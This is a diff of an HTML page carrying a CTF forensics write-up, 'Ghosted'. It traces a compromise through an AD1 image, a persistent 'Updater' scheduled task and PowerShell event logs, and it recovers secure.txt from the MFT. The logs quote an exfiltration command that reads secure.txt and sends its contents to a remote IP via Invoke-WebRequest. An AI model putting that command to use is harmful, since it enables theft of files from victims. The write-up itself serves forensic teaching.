@@ -17,21 +17,10 @@
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
-  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf2">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf2">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf2" defer></script>
   
-  <script>
-    window.MathJax = {
-      tex: {
-        inlineMath: [['\\(', '\\)'], ['$', '$']],
-        displayMath: [['\\[', '\\]'], ['$$', '$$']],
-        processEscapes: true
-      },
-      options: { skipHtmlTags: ['script', 'noscript', 'style', 'textarea', 'pre', 'code'] }
-    };
-  </script>
-  <script defer src="https://cdn.jsdelivr.net/npm/mathjax@3/es5/tex-chtml.js"></script>
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-ghosted">
   <a class="skip-link" href="#kb-main">Skip to content</a>
@@ -140,8 +129,7 @@
 <h2 id="4-detailed-investigation-walkthrough">4. Detailed Investigation Walkthrough</h2>
 <h3 id="phase-1-mounting-and-triage-of-imagead1">Phase 1: Mounting and Triage of <code>Image.ad1</code></h3>
 <p>The evidence file is supplied as an AccessData logical content container (<code>Image.ad1</code>). Adding this evidence item into <strong>FTK Imager</strong> reveals a targeted collection structure:</p>
-<div class="language-text highlight">
-<span></span><code>Image.ad1
+<div class="language-text highlight"><pre><span></span><code>Image.ad1
 └── Custom Content Image([Multi]) [AD1]
     └── C:\NONAME [NTFS]
         └── [root]
@@ -150,7 +138,7 @@
             ├── $MFT
             ├── Users
             └── Windows
-</code></div>
+</code></pre></div>
 <p>Inspecting <code>Users\Immortal_ibr\Downloads</code> identifies an installer binary:</p>
 <ul>
 <li><code>Easy File Sharing Web Server.exe</code></li>
@@ -175,8 +163,7 @@
 <p>Threat actors routinely leverage Scheduled Tasks for persistence. Examining task definitions in:
 <code>Windows\System32\Tasks\</code></p>
 <p>Reveals an unregistered or non-standard scheduled task XML definition named <strong><code>Updater</code></strong>.</p>
-<div class="language-text highlight">
-<span></span><code>&lt;?xml version="1.0" encoding="UTF-16"?&gt;
+<div class="language-text highlight"><pre><span></span><code>&lt;?xml version="1.0" encoding="UTF-16"?&gt;
 &lt;Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"&gt;
   &lt;Triggers&gt;
     &lt;LogonTrigger&gt;
@@ -189,7 +176,7 @@
     &lt;/Exec&gt;
   &lt;/Actions&gt;
 &lt;/Task&gt;
-</code></div>
+</code></pre></div>
 <h4 id="analytical-findings">Analytical Findings:</h4>
 <ul>
 <li>
@@ -210,14 +197,13 @@
 <code>Windows\System32\winevt\Logs\</code></p>
 <p>Specifically, <strong><code>Microsoft-Windows-PowerShell%4Operational.evtx</code></strong> was examined for ScriptBlock Logging (<code>Event ID 4104</code>) and execution pipeline failures (<code>Event ID 4100</code>).</p>
 <p>Under events logged on <strong>8/14/2025 at 4:44:45 AM</strong>, an alert captures an anomalous network request failure:</p>
-<div class="language-text highlight">
-<span></span><code>Error Message = The underlying connection was closed: An unexpected error occurred on a send.
+<div class="language-text highlight"><pre><span></span><code>Error Message = The underlying connection was closed: An unexpected error occurred on a send.
 Fully Qualified Error ID = WebCmdletWebResponseException,Microsoft.PowerShell.Commands.InvokeWebRequestCommand
 
 Context:
     Host Application = powershell.exe Invoke-WebRequest https://192.168.xx.xxx:8080/?ex=$(Get-Content C:\Users\Immortal_ibr\Desktop\Important docs\secure.txt)
     User = DESKTOP-MMN0N2M\Immortal_ibr
-</code></div>
+</code></pre></div>
 <h4 id="analytical-findings_1">Analytical Findings:</h4>
 <ol>
 <li>
@@ -242,18 +228,16 @@ Context:
 <p>Perform a Unicode string search for <code>secure.txt</code>:</p>
 </li>
 </ol>
-<div class="language-text highlight">
-<span></span><code>73 00 65 00 63 00 75 00 72 00 65 00 2E 00 74 00 78 00 74 00  (s.e.c.u.r.e...t.x.t)
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>73 00 65 00 63 00 75 00 72 00 65 00 2E 00 74 00 78 00 74 00  (s.e.c.u.r.e...t.x.t)
+</code></pre></div>
 <p>The initial hit resolves to an LNK file artifact (<code>secure.txt.lnk</code>). Continuing search (<code>F3</code> / Next Hit) locates the dedicated file record:</p>
-<div class="language-text highlight">
-<span></span><code>Offset 6875cf0:  0A 03 73 00 65 00 63 00-75 00 72 00 65 00 2E 00  ..s.e.c.u.r.e..
+<div class="language-text highlight"><pre><span></span><code>Offset 6875cf0:  0A 03 73 00 65 00 63 00-75 00 72 00 65 00 2E 00  ..s.e.c.u.r.e..
 Offset 6875d00:  74 00 78 00 74 00 00 00-40 00 00 00 28 00 00 00  t.x.t...@...(
 Offset 6875d30:  80 00 00 00 40 00 00 00-00 00 18 00 00 00 01 00  €...@...........
 Offset 6875d40:  23 00 00 00 18 00 00 00-76 65 72 79 5F 69 6D 70  #.......very_imp
 Offset 6875d50:  6F 72 74 61 6E 74 5F 70-69 65 63 65 5F 6F 66 5F  ortant_piece_of_
 Offset 6875d60:  69 6E 66 6F 72 6D 61 74-69 6F 6E 00 65 00 77 00  information.e.w.
-</code></div>
+</code></pre></div>
 <h4 id="parsing-breakdown">Parsing Breakdown:</h4>
 <ul>
 <li>
